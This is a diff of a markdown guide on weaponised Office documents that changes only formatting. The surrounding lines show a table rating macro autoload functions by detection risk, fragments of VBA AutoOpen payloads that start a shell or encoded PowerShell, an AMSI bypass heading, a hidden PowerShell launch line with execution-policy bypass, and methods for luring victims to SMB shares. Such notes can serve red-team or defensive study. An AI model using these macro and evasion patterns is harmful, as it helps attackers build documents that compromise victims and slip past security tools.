@@ -52,7 +52,7 @@ file -i document.doc
 ### Macro Autoload Functions
 
 | Function | Detection Risk | Notes |
-|----------|----------------|-------|
+| ----------|----------------|-------|
 | `AutoOpen()` | High | Most common, heavily monitored |
 | `Document_Open()` | High | Common alternative |
 | `AutoOpen` (no parens) | Medium | Less common variant |
@@ -61,6 +61,7 @@ file -i document.doc
 ### Macro Payload Patterns
 
 #### Basic Shell Execution
+
 ```vba
 Sub AutoOpen()
     Dim Shell As Object
@@ -70,6 +71,7 @@ End Sub
 ```
 
 #### Encoded PowerShell (Evasion)
+
 ```vba
 Sub AutoOpen()
     CreateObject("WScript.Shell").Exec (
@@ -80,6 +82,7 @@ End Sub
 ```
 
 #### AMSI Bypass Pattern
+
 ```vba
 Sub AutoOpen()
     Dim code As String
@@ -343,7 +346,7 @@ objShell.Run "powershell.exe -nop -w hidden -ep bypass -enc " & encoded, 0, Fals
 ### Methods
 
 | Method | Description | Risk |
-|--------|-------------|------|
+| --------|-------------|------|
 | Invisible images | Embed images from SMB share | Low |
 | LNK files | Point to UNC path | Medium |
 | HTML email | Link to SMB share | Low |
